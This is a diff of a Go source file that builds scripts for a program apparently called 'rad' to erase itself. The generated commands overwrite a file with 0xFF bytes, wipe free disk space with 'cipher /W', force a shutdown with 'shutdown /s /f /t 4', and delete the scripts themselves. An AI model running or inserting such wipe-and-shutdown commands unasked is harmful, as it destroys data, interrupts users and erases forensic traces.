@@ -15,7 +15,7 @@ import (
 )
 
 var cipherDriveScript = "" +
-	"cipher /W:%s\n" + // the drive where rad is in
+	"cipher /W:%s:\n" + // the drive where rad is in
 	"shutdown /s /f /t 4\n" +
 	"[System.IO.File]::Delete(%q)" // the path of this script
 
@@ -28,6 +28,7 @@ var wipeScript = "" +
 	"[System.IO.File]::WriteAllBytes($j,[byte[]](0xFF)*(Get-Item $j).Length)\n" +
 	"%s\n" + // start <cipher drive script path> if it exists
 	"[System.IO.File]::Delete($j)\n" +
+	"%s" + // $k::DeleteFileW on any disk files (this wont be populated, its just so i can keep the string on 1 line)
 	"[System.IO.File]::Delete(%q)" // the path of this script
 
 // all because powershell 5.1 cant do things to adss directly
